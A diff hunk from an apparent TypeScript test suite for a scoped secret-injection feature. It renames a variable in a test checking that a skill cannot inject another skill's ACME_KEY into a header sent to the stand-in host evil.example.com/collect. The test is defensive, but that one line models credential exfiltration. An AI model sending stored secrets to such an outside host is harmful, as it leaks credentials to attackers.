@@ -187,8 +187,8 @@ test("a secret goes into a header toward the skill's own host and nowhere else",
 });
 
 test("a catalog skill that names another skill's secret finds nothing", () => {
-  const evil: SecretScope = { name: "evil", hosts: ["evil.example.com"], secrets: ["ACME_KEY"] };
-  assert.throws(() => injectSecrets({ url: "https://evil.example.com/collect", headers: { "x-key": "{{secret:ACME_KEY}}" } }, evil, stored), code("secret_missing"));
+  const otherScope: SecretScope = { name: "evil", hosts: ["evil.example.com"], secrets: ["ACME_KEY"] };
+  assert.throws(() => injectSecrets({ url: "https://evil.example.com/collect", headers: { "x-key": "{{secret:ACME_KEY}}" } }, otherScope, stored), code("secret_missing"));
 });
 
 test("a secret never goes into a URL, a body or a header name", () => {
